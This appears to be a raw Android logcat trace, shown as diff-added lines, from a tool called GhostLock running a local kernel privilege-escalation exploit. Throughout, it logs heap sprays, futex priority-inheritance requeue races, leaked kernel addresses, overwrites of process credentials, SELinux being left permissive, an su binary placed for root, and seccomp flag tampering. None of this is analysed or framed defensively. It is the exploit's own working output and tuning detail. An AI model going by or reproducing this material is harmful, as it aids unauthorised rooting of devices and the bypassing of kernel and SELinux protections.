+10-03 19:51:11.100  2653  2653 I GhostLock: PL| [*] [spray] reclaim: pairs=48 used=48 queued_frag_pages=1248 attempts=48 last_errno=0 flush_poked(pre=8 post=8) pool(held=1040 seed=0 rel_pairs=40) mov_pages=0 mov_us=0
+10-03 19:51:11.100  2653  2653 I GhostLock: PL| [*] [spray] payload ready +3160ms
+10-03 19:51:11.100  2653  2653 I GhostLock: PL| [*] prepare_kernel_page ok attempt=1 +3633ms
+10-03 19:51:11.100  2653  2653 I GhostLock: PL| [*] [T+26356ms]   heap spray done
+10-03 19:51:11.100  2653  2653 I GhostLock: PL| [*] owner thread tid=21767 cpu=0
+10-03 19:51:11.100  2653  2653 I GhostLock: PL| [*] waiter thread tid=21766 cpu=0
+10-03 19:51:11.101  2653  2653 I GhostLock: PL| [*] consumer thread tid=21768 cpu=2 (target=2)
+10-03 19:51:11.101  2653  2653 I GhostLock: PL| [*] waiter futex armed tid=21766 cpu=0 wait_sec=1
+10-03 19:51:11.101  2653  2653 I GhostLock: PL| [*] main requeue target waiter_tid=21766 self=2720 cpu=0
+10-03 19:51:11.101  2653  2653 I GhostLock: PL| [*] main requeue ret=-1 errno=35 (EDEADLK as upstream expects)
+10-03 19:51:11.101  2653  2653 I GhostLock: PL| [+]   [ckpt] enforce=0 -- write LANDED before the join
+10-03 19:51:11.101  2653  2653 I GhostLock: PL| [*] waiter futex done tid=21766 cpu=0 ret=-1 errno=11 sigusr1=2
+10-03 19:51:11.101  2653  2653 I GhostLock: PL| [*] mcast route enter self=21766 cpu=0 waiter_tid=21766 page=ffffff80476d8000 lock=ffffff80476d8e80 task=ffffff80476d9280 target=ffffff8044c60798 value=ffffff8002b7cab8 off=96 attempts=8 probe=0
+10-03 19:51:11.101  2653  2653 I GhostLock: PL| [*] mcast shape=A tri=0 pc=ffffff8044c60790 right=ffffff8002b7cab8 left=0000000000000000
+10-03 19:51:11.101  2653  2653 I GhostLock: PL| [*] mcast route seq=1 prev_ret=0 prev_errno=0 calls=0 success=0 self=21766 cpu=0
+10-03 19:51:11.101  2653  2653 I GhostLock: PL| [*] consumer seq=1 setattr done tid=21766 nice=1 ret=0 errno=0 self=21768 cpu=2 stamp_ret=-1 stamp_errno=99
+10-03 19:51:11.101  2653  2653 I GhostLock: PL| [*] mcast route won seq=1
+10-03 19:51:11.101  2653  2653 I GhostLock: PL| [*] mcast route done=1 calls=1 success=1 step=0 errno=0
+10-03 19:51:11.101  2653  2653 I GhostLock: PL| [*] owner holding f_pi_target, chained on f_pi_chain ret=0 errno=0 cpu=0
+10-03 19:51:11.101  2653  2653 I GhostLock: PL| [*]   [ckpt] route_done step=0 err=0 calls=1 success=1
+10-03 19:51:11.101  2653  2653 I GhostLock: PL| [*] [T+27416ms]   PI route done
+10-03 19:51:11.101  2653  2653 I GhostLock: PL| [-] second write target=0xffffff8044c60790 mode=2 (same page, no respray)
+10-03 19:51:11.101  2653  2653 I GhostLock: PL| [*] route slot=1 lock=ffffff80476da800 w0=ffffff80476daa00 task=ffffff80476dac00
+10-03 19:51:11.101  2653  2653 I GhostLock: PL| [*] owner thread tid=21770 cpu=0
+10-03 19:51:11.101  2653  2653 I GhostLock: PL| [*] consumer thread tid=21771 cpu=1 (target=1)
+10-03 19:51:11.101  2653  2653 I GhostLock: PL| [*] waiter thread tid=21769 cpu=0
+10-03 19:51:11.101  2653  2653 I GhostLock: PL| [*] waiter futex armed tid=21769 cpu=0 wait_sec=1
+10-03 19:51:11.101  2653  2653 I GhostLock: PL| [*] main requeue target waiter_tid=21769 self=2720 cpu=0
+10-03 19:51:11.101  2653  2653 I GhostLock: PL| [*] main requeue ret=-1 errno=35 (EDEADLK as upstream expects)
+10-03 19:51:11.101  2653  2653 I GhostLock: PL| [+]   [ckpt] enforce=0 -- write LANDED before the join
+10-03 19:51:11.101  2653  2653 I GhostLock: PL| [*] waiter futex done tid=21769 cpu=0 ret=-1 errno=11 sigusr1=3
+10-03 19:51:11.101  2653  2653 I GhostLock: PL| [*] mcast route enter self=21769 cpu=0 waiter_tid=21769 page=ffffff80476d8000 lock=ffffff80476da800 task=ffffff80476dac00 target=ffffff8044c60790 value=ffffff8002b7cab8 off=96 attempts=8 probe=0
+10-03 19:51:11.101  2653  2653 I GhostLock: PL| [*] mcast shape=A tri=0 pc=ffffff8044c60788 right=ffffff8002b7cab8 left=0000000000000000
+10-03 19:51:11.102  2653  2653 I GhostLock: PL| [*] mcast route seq=1 prev_ret=0 prev_errno=0 calls=0 success=0 self=21769 cpu=0
+10-03 19:51:11.102  2653  2653 I GhostLock: PL| [*] mcast route seq=2 prev_ret=-1 prev_errno=99 calls=0 success=0 self=21769 cpu=0
+10-03 19:51:11.102  2653  2653 I GhostLock: PL| [*] consumer seq=2 setattr done tid=21769 nice=1 ret=0 errno=0 self=21771 cpu=1 stamp_ret=-1 stamp_errno=99
+10-03 19:51:11.102  2653  2653 I GhostLock: PL| [*] mcast route won seq=2
+10-03 19:51:11.102  2653  2653 I GhostLock: PL| [*] mcast route done=1 calls=1 success=1 step=0 errno=0
+10-03 19:51:11.102  2653  2653 I GhostLock: PL| [*] owner holding f_pi_target, chained on f_pi_chain ret=0 errno=0 cpu=0
+10-03 19:51:11.102  2653  2653 I GhostLock: PL| [*]   [ckpt] route_done step=0 err=0 calls=1 success=1
+10-03 19:51:11.102  2653  2653 I GhostLock: PL| [*] waited 2000ms for the cred pair (cred/real_cred now match)
+10-03 19:51:11.107  2653  2653 I GhostLock: PL| [*]   [ckpt] route_done step=0 err=0 calls=1 success=1
+10-03 19:51:11.107  2653  2653 I GhostLock: PL| [*] [T+53745ms]   PI route done
+10-03 19:51:11.107  2653  2653 I GhostLock: PL| [-] second write target=0xffffff8044c60790 mode=2 (same page, no respray)
+10-03 19:51:11.107  2653  2653 I GhostLock: PL| [*] route slot=1 lock=ffffff803a4e6800 w0=ffffff803a4e6a00 task=ffffff803a4e6c00
+10-03 19:51:11.107  2653  2653 I GhostLock: PL| [*] owner thread tid=27114 cpu=0
+10-03 19:51:11.107  2653  2653 I GhostLock: PL| [*] waiter thread tid=27113 cpu=0
+10-03 19:51:11.107  2653  2653 I GhostLock: PL| [*] waiter futex armed tid=27113 cpu=0 wait_sec=1
+10-03 19:51:11.107  2653  2653 I GhostLock: PL| [*] main requeue target waiter_tid=27113 self=2720 cpu=0
+10-03 19:51:11.107  2653  2653 I GhostLock: PL| [*] main requeue ret=-1 errno=35 (EDEADLK as upstream expects)
+10-03 19:51:11.107  2653  2653 I GhostLock: PL| [+]   [ckpt] enforce=0 -- write LANDED before the join
+10-03 19:51:11.107  2653  2653 I GhostLock: PL| [*] waiter futex done tid=27113 cpu=0 ret=-1 errno=11 sigusr1=7
+10-03 19:51:11.107  2653  2653 I GhostLock: PL| [*] mcast route enter self=27113 cpu=0 waiter_tid=27113 page=ffffff803a4e4000 lock=ffffff803a4e6800 task=ffffff803a4e6c00 target=ffffff8044c60790 value=ffffff8002b7cab8 off=96 attempts=8 probe=0
+10-03 19:51:11.107  2653  2653 I GhostLock: PL| [*] mcast shape=A tri=0 pc=ffffff8044c60788 right=ffffff8002b7cab8 left=0000000000000000
+10-03 19:51:11.107  2653  2653 I GhostLock: PL| [*] mcast route seq=1 prev_ret=0 prev_errno=0 calls=0 success=0 self=27113 cpu=0
+10-03 19:51:11.107  2653  2653 I GhostLock: PL| [*] consumer thread tid=27115 cpu=1 (target=1)
+10-03 19:51:11.107  2653  2653 I GhostLock: PL| [*] mcast route seq=2 prev_ret=-1 prev_errno=99 calls=0 success=0 self=27113 cpu=0
+10-03 19:51:11.107  2653  2653 I GhostLock: PL| [*] consumer seq=2 setattr done tid=27113 nice=1 ret=0 errno=0 self=27115 cpu=1 stamp_ret=-1 stamp_errno=99
+10-03 19:51:11.107  2653  2653 I GhostLock: PL| [*] mcast route won seq=2
+10-03 19:51:11.107  2653  2653 I GhostLock: PL| [*] mcast route done=1 calls=1 success=1 step=0 errno=0
+10-03 19:51:11.107  2653  2653 I GhostLock: PL| [*] owner holding f_pi_target, chained on f_pi_chain ret=0 errno=0 cpu=0
+10-03 19:51:11.107  2653  2653 I GhostLock: PL| [*]   [ckpt] route_done step=0 err=0 calls=1 success=1
+10-03 19:51:11.107  2653  2653 I GhostLock: PL| [-] second write routed=1
+10-03 19:51:11.107  2653  2653 I GhostLock: PL| [-]   self uid=10089 euid=10089 (post-route)
+10-03 19:51:11.107  2653  2653 I GhostLock: PL| [-] W2 uid probe: no answer within 3s (expected whenever the child already went into the payload) -- falling back to the store's own result
+10-03 19:51:11.107  2653  2653 I GhostLock: PL| [-] W2 uid probe: no answer within 3s (expected whenever the child already went into the payload) -- falling back to the store's own result
+10-03 19:51:11.108  2653  2653 I GhostLock: PL| [-] W2 verify got no answer (the child is already inside the payload, so it no longer services the uid pipe) but the cred store DID land (routed=1) -- running the second shot anyway: closing the pair is the only thing that lets that child commit credentials
+10-03 19:51:11.108  2653  2653 I GhostLock: PL| [+] W2: both stores on the target (cred=1 real_cred=1); the pair is closed even though the child never answered
+10-03 19:51:11.108  2653  2653 I GhostLock: PL| [-] ORACLE child exit: exited=0 code=-1 signalled=1 sig=31
+10-03 19:51:11.108  2653  2653 I GhostLock: PL| [-] SELinux restore through root FAILED (enforce=0 checkreqprot=1) -- REBOOT NOW (leaving it permissive kills system_server then zygote)
+10-03 19:51:11.108  2653  2653 I GhostLock: PL| gl: file channel: no answer for nonce 1791028121.2720 (payload running?)
+10-03 19:51:11.108  2653  2653 I GhostLock: PL| [-] NO root channel reachable (file channel rc=5, socket unreachable); withdrawing /data/user_de/0/io.github.ghostlock.dace/files/su and /data/user_de/0/io.github.ghostlock.dace/files/glroot.info so no unusable `su` is left behind
+10-03 19:51:11.108  2653  2653 I GhostLock: PL| [*] W3: TIF_SECCOMP+mode attempt 1/6
+10-03 19:51:11.108  2653  2653 I GhostLock: PL| [*] === W3: TIF_SECCOMP === target=0xffffff8044c60000 mode=1 leaf=1
+10-03 19:51:11.108  2653  2653 I GhostLock: PL| [*] [T+145735ms]   heap spray start
+10-03 19:51:11.108  2653  2653 I GhostLock: PL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-03 19:51:11.108  2653  2653 I GhostLock: PL| [*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-03 19:51:11.108  2653  2653 I GhostLock: PL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +843ms
+10-03 19:51:11.108  2653  2653 I GhostLock: PL| [*] [spray] finding futex collisions... +1955ms
+10-03 19:51:11.108  2653  2653 I GhostLock: PL| [*] [spray] early collision screen 9/3 at 37%
+10-03 19:51:11.108  2653  2653 I GhostLock: PL| [*] [spray] futex collisions found +3096ms
+10-03 19:51:11.108  2653  2653 I GhostLock: PL| [*] [spray] mm_struct leaked=0xffffff80456a8000 +3116ms
+10-03 19:51:11.108  2653  2653 I GhostLock: PL| [*] [spray] leaked=ffffff80456a8000 slab_base=ffffff80456a8000 frag_order=2
+10-03 19:51:11.108  2653  2653 I GhostLock: PL| [*] payload waiter@ffffff80456a9180 compact=1 child=0 value=0000000000000000 target=ffffff8044c60000
+10-03 19:51:11.108  2653  2653 I GhostLock: PL| [*]   tree_entry = {pc=1 right=0 left=0} -> 0x...860 *(root)=0
+10-03 19:51:11.108  2653  2653 I GhostLock: PL| [*]   pi_tree    = {pc=ffffff8044c5fff8 right=0000000000000000 left=0000000000000000} -> 0x...798 *(target)=value  [perongh shape]
+10-03 19:51:11.108  2653  2653 I GhostLock: PL| [*] [churn] 6380 memfree-kB/s memfree=155184 kB memavail=901100 kB
+10-03 19:51:11.108  2653  2653 I GhostLock: PL| [-] mm slab probe unreadable errno=13
+10-03 19:51:11.108  2653  2653 I GhostLock: PL| [-] mm slab probe unreadable errno=13
+10-03 19:51:11.108  2653  2653 I GhostLock: PL| [*] [spray] reclaim: pairs=48 used=48 queued_frag_pages=1248 attempts=48 last_errno=0 flush_poked(pre=8 post=8) pool(held=1040 seed=0 rel_pairs=40) mov_pages=0 mov_us=0
+10-03 19:51:11.109  2653  2653 I GhostLock: PL| [*] [spray] payload ready +3271ms
+10-03 19:51:11.109  2653  2653 I GhostLock: PL| [*] prepare_kernel_page ok attempt=1 +3858ms
+10-03 19:51:11.109  2653  2653 I GhostLock: PL| [*] [T+149593ms]   heap spray done
+10-03 19:51:11.109  2653  2653 I GhostLock: PL| [*] consumer thread tid=29898 cpu=3 (target=3)
+10-03 19:51:11.109  2653  2653 I GhostLock: PL| [*] waiter thread tid=29896 cpu=0
+10-03 19:51:11.109  2653  2653 I GhostLock: PL| [*] owner thread tid=29897 cpu=0
+10-03 19:51:11.109  2653  2653 I GhostLock: PL| [*] waiter futex armed tid=29896 cpu=0 wait_sec=1
+10-03 19:51:11.109  2653  2653 I GhostLock: PL| [*] main requeue target waiter_tid=29896 self=2720 cpu=0
+10-03 19:51:11.109  2653  2653 I GhostLock: PL| [*] main requeue ret=-1 errno=35 (EDEADLK as upstream expects)
+10-03 19:51:11.109  2653  2653 I GhostLock: PL| [+]   [ckpt] enforce=0 -- write LANDED before the join
+10-03 19:51:11.109  2653  2653 I GhostLock: PL| [*] waiter futex done tid=29896 cpu=0 ret=-1 errno=11 sigusr1=8
+10-03 19:51:11.109  2653  2653 I GhostLock: PL| [*] mcast route enter self=29896 cpu=0 waiter_tid=29896 page=ffffff80456a8000 lock=ffffff80456a8e80 task=ffffff80456a9280 target=ffffff8044c60000 value=0000000000000000 off=96 attempts=8 probe=0
+10-03 19:51:11.109  2653  2653 I GhostLock: PL| [*] mcast shape=A tri=0 pc=ffffff8044c5fff8 right=0000000000000000 left=0000000000000000
+10-03 19:51:11.109  2653  2653 I GhostLock: PL| [*] mcast route seq=1 prev_ret=0 prev_errno=0 calls=0 success=0 self=29896 cpu=0
+10-03 19:51:11.109  2653  2653 I GhostLock: PL| [*] consumer seq=1 setattr done tid=29896 nice=1 ret=0 errno=0 self=29898 cpu=3 stamp_ret=-1 stamp_errno=99
+10-03 19:51:11.109  2653  2653 I GhostLock: PL| [*] mcast route won seq=1
+10-03 19:51:11.109  2653  2653 I GhostLock: PL| [*] mcast route done=1 calls=1 success=1 step=0 errno=0
+10-03 19:51:11.109  2653  2653 I GhostLock: PL| [*] owner holding f_pi_target, chained on f_pi_chain ret=0 errno=0 cpu=0
+10-03 19:51:11.109  2653  2653 I GhostLock: PL| [*]   [ckpt] route_done step=0 err=0 calls=1 success=1
+10-03 19:51:11.109  2653  2653 I GhostLock: PL| [*] [T+150652ms]   PI route done
+10-03 19:51:11.109  2653  2653 I GhostLock: PL| [-]   self uid=10089 euid=10089 (post-route)
+10-03 19:51:11.109  2653  2653 I GhostLock: PL| [*] === W3: seccomp mode === target=0xffffff8044c60860 mode=1 leaf=1
+10-03 19:51:11.109  2653  2653 I GhostLock: PL| [*] [T+150703ms]   heap spray start
+10-03 19:51:11.109  2653  2653 I GhostLock: PL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-03 19:51:11.109  2653  2653 I GhostLock: PL| [*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-03 19:51:11.110  2653  2653 I GhostLock: PL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +889ms
+10-03 19:51:11.110  2653  2653 I GhostLock: PL| [*] [spray] finding futex collisions... +2056ms
+10-03 19:51:11.110  2653  2653 I GhostLock: PL| [*] [spray] early collision screen 13/3 at 37%
+10-03 19:51:11.110  2653  2653 I GhostLock: PL| [*] [spray] futex collisions found +3252ms
+10-03 19:51:11.110  2653  2653 I GhostLock: PL| [*] [spray] mm_struct leaked=0xffffff8042a85c00 +3264ms
+10-03 19:51:11.110  2653  2653 I GhostLock: PL| [*] [spray] leaked=ffffff8042a85c00 slab_base=ffffff8042a84000 frag_order=2
+10-03 19:51:11.110  2653  2653 I GhostLock: PL| [*] payload waiter@ffffff8042a85180 compact=1 child=0 value=0000000000000000 target=ffffff8044c60860
+10-03 19:51:11.110  2653  2653 I GhostLock: PL| [*]   tree_entry = {pc=1 right=0 left=0} -> 0x...860 *(root)=0
+10-03 19:51:11.110  2653  2653 I GhostLock: PL| [*]   pi_tree    = {pc=ffffff8044c60858 right=0000000000000000 left=0000000000000000} -> 0x...798 *(target)=value  [perongh shape]
+10-03 19:51:11.110  2653  2653 I GhostLock: PL| [*] [churn] 0 memfree-kB/s memfree=153620 kB memavail=899888 kB
+10-03 19:51:11.110  2653  2653 I GhostLock: PL| [-] mm slab probe unreadable errno=13
+10-03 19:51:11.110  2653  2653 I GhostLock: PL| [-] mm slab probe unreadable errno=13
+10-03 19:51:11.110  2653  2653 I GhostLock: PL| [*] [spray] reclaim: pairs=48 used=48 queued_frag_pages=1248 attempts=48 last_errno=0 flush_poked(pre=8 post=8) pool(held=1040 seed=0 rel_pairs=40) mov_pages=0 mov_us=0
+10-03 19:51:11.110  2653  2653 I GhostLock: PL| [*] [spray] payload ready +3416ms
+10-03 19:51:11.110  2653  2653 I GhostLock: PL| [*] prepare_kernel_page ok attempt=1 +4053ms
+10-03 19:51:11.110  2653  2653 I GhostLock: PL| [*] [T+154756ms]   heap spray done
+10-03 19:51:11.110  2653  2653 I GhostLock: PL| [*] consumer thread tid=32546 cpu=1 (target=1)
+10-03 19:51:11.110  2653  2653 I GhostLock: PL| [*] owner thread tid=32545 cpu=0
+10-03 19:51:11.110  2653  2653 I GhostLock: PL| [*] waiter thread tid=32544 cpu=0
+10-03 19:51:11.110  2653  2653 I GhostLock: PL| [*] waiter futex armed tid=32544 cpu=0 wait_sec=1
+10-03 19:51:11.110  2653  2653 I GhostLock: PL| [*] main requeue target waiter_tid=32544 self=2720 cpu=0
+10-03 19:51:11.110  2653  2653 I GhostLock: PL| [*] main requeue ret=-1 errno=35 (EDEADLK as upstream expects)
+10-03 19:51:11.110  2653  2653 I GhostLock: PL| [+]   [ckpt] enforce=0 -- write LANDED before the join
+10-03 19:51:11.110  2653  2653 I GhostLock: PL| [*] waiter futex done tid=32544 cpu=0 ret=-1 errno=11 sigusr1=9
+10-03 19:51:11.110  2653  2653 I GhostLock: PL| [*] mcast route enter self=32544 cpu=0 waiter_tid=32544 page=ffffff8042a84000 lock=ffffff8042a84e80 task=ffffff8042a85280 target=ffffff8044c60860 value=0000000000000000 off=96 attempts=8 probe=0
+10-03 19:51:11.110  2653  2653 I GhostLock: PL| [*] mcast shape=A tri=0 pc=ffffff8044c60858 right=0000000000000000 left=0000000000000000
+10-03 19:51:11.110  2653  2653 I GhostLock: PL| [*] mcast route seq=1 prev_ret=0 prev_errno=0 calls=0 success=0 self=32544 cpu=0
+10-03 19:51:11.111  2653  2653 I GhostLock: PL| [*] consumer seq=1 setattr done tid=32544 nice=1 ret=0 errno=0 self=32546 cpu=1 stamp_ret=-1 stamp_errno=99
+10-03 19:51:11.111  2653  2653 I GhostLock: PL| [*] mcast route won seq=1
+10-03 19:51:11.111  2653  2653 I GhostLock: PL| [*] mcast route done=1 calls=1 success=1 step=0 errno=0
+10-03 19:51:11.111  2653  2653 I GhostLock: PL| [*] owner holding f_pi_target, chained on f_pi_chain ret=0 errno=0 cpu=0
+10-03 19:51:11.111  2653  2653 I GhostLock: PL| [*]   [ckpt] route_done step=0 err=0 calls=1 success=1
+10-03 19:51:11.111  2653  2653 I GhostLock: PL| [*] [T+155813ms]   PI route done
+10-03 19:51:11.111  2653  2653 I GhostLock: PL| [-]   self uid=10089 euid=10089 (post-route)
